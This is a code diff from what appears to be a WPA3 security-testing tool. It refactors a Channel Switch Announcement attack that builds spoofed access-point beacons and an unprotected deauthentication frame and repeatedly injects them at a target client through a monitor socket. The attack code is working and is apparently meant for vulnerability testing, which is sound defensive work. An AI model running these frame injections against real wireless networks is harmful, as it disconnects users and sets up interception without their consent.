@@ -8,6 +8,7 @@
 #include "net_parser/dot11/dot11_defs.h"
 #include "attacks/DoS_soft/deauth/deauth.h"
 #include "attacks/components/setup_connections.h"
+#include "attacks/mc_mitm/MonitorSocket.h"
 #include "attacks/mc_mitm/wifi_util.h"
 #include "ex_program/external_actors/ExternalConn.h"
 #include "ex_program/hostapd/hostapd_helper.h"
@@ -19,6 +20,7 @@
 #include "net_parser/radiotap_defs.h"
 #include "observer/observers.h"
 #include "observer/tshark_wrapper.h"
+#include <tins/tins.h>
 #include "scan/active/scan_AP.h"
 #include "system/hw_capabilities.h"
 #include "system/netlink_guards.h"
@@ -26,7 +28,6 @@
 namespace wpa3_tester::CSA_attack {
 using namespace std;
 using namespace filesystem;
-using namespace Tins;
 using namespace chrono;
 using namespace observer::tshark;
 static void patch_ies(frame_raw_t &raw, const Channel &ap_channel) {
@@ -90,13 +91,11 @@ frame_raw_t get_CSA_beacon(const MacAddr &ap_mac, const Channel &ap_channel, con
 	return raw;
 }
 vector<frame_raw_t> get_CSA_frames(const MacAddr &ap_mac, const Channel &ap_channel,
-	const Channel &new_channel, const unique_ptr<Dot11Beacon> &beacon, const MacAddr &sta_mac,
+	const Channel &new_channel, const frame_raw_t *beacon_raw, const MacAddr &sta_mac,
 	const bool add_deauth) {
 	vector<frame_raw_t> frames;
-	const frame_raw_t src_raw = beacon ? beacon->serialize() : frame_raw_t{};
-	const frame_raw_t *src_ptr = beacon ? &src_raw : nullptr;
 	for(int c = CHANNEL_SWITCH_MAX; c >= 0; --c)
-		frames.push_back(get_CSA_beacon(ap_mac, ap_channel, new_channel, c, src_ptr));
+		frames.push_back(get_CSA_beacon(ap_mac, ap_channel, new_channel, c, beacon_raw));
 	// after switch_count=0: inject unprotected Deauth
 	if(add_deauth) frames.push_back(deauth_attack::make_deauth(ap_mac, sta_mac));
 	return frames;
@@ -116,25 +115,27 @@ void update_time_CSA_frames(vector<frame_raw_t> &frames, const uint64_t ap_tsf_b
 			raw[ts_off + i] = static_cast<uint8_t>(ts >> (8 * i));
 	}
 }
-static void send_CSA_frames(PacketSender &sender, vector<frame_raw_t> &frames, const uint64_t ap_tsf_base,
-	const steady_clock::time_point capture_time) {
+static void send_CSA_frames(const MonitorSocket &sender, vector<frame_raw_t> &frames,
+	const uint64_t ap_tsf_base, const steady_clock::time_point capture_time, const Channel &ch) {
 	update_time_CSA_frames(frames, ap_tsf_base, capture_time);
-	for(const auto &raw : frames) {
-		RadioTap rt(raw.data(), raw.size());
-		sender.send(rt);
-	}
+	for(const auto &raw : frames)
+		sender.send(raw, ch);
 }
 void check_vulnerable(const MacAddr &ap_mac, const MacAddr &sta_mac, const string &iface_name,
 	const string &ssid, const Channel &ap_channel, const Channel &new_channel, const int ms_interval,
 	const int attack_time, const int RSN_scan_timeout_sec , const optional<string> &netns) {
 	netlink_helper::NetNSContext ns_ctx(netns);
-	PacketSender sender{ iface_name };
+	const MonitorSocket sender(iface_name, netns);
 	const auto end_time = steady_clock::now() + seconds(attack_time);
-	const unique_ptr<Dot11Beacon> beacon =
-		scan::RSN_scan(iface_name, RSN_scan_timeout_sec, ap_mac, nullopt, netns);
-	if(!beacon) throw run_err("Not found beacon for reproduce");
-	const uint64_t ap_tsf0 = beacon->timestamp();
+	const auto beacon_ptr = scan::RSN_scan(iface_name, RSN_scan_timeout_sec, ap_mac, nullopt, netns);
+	if(!beacon_ptr) throw run_err("Not found beacon for reproduce");
+	const frame_raw_t beacon_raw = beacon_ptr->serialize();
 	const auto scan_time = steady_clock::now();
+	const uint16_t rt_len = radiotap::get_rt_len(beacon_raw);
+	const size_t tsf_off = rt_len + sizeof(dot11::MgmtHdr);
+	uint64_t ap_tsf0 = 0;
+	if(beacon_raw.size() >= tsf_off + sizeof(uint64_t))
+		for(int i = 0; i < 8; ++i) ap_tsf0 |= static_cast<uint64_t>(beacon_raw[tsf_off + i]) << (8 * i);
 	log(LogLevel::INFO,
 		"check_vulnerable called with:\n"
 		"AP MAC: {}\n"
@@ -147,9 +148,9 @@ void check_vulnerable(const MacAddr &ap_mac, const MacAddr &sta_mac, const strin
 		iface_name,
 		ap_channel.ch_num,
 		ssid);
-	vector<frame_raw_t> frames = get_CSA_frames(ap_mac, ap_channel, new_channel, beacon, sta_mac, true);
+	vector<frame_raw_t> frames = get_CSA_frames(ap_mac, ap_channel, new_channel, &beacon_raw, sta_mac, true);
 	while(steady_clock::now() < end_time) {
-		send_CSA_frames(sender, frames, ap_tsf0, scan_time);
+		send_CSA_frames(sender, frames, ap_tsf0, scan_time, ap_channel);
 		interruptible_sleep(milliseconds(ms_interval));
 	}
 }
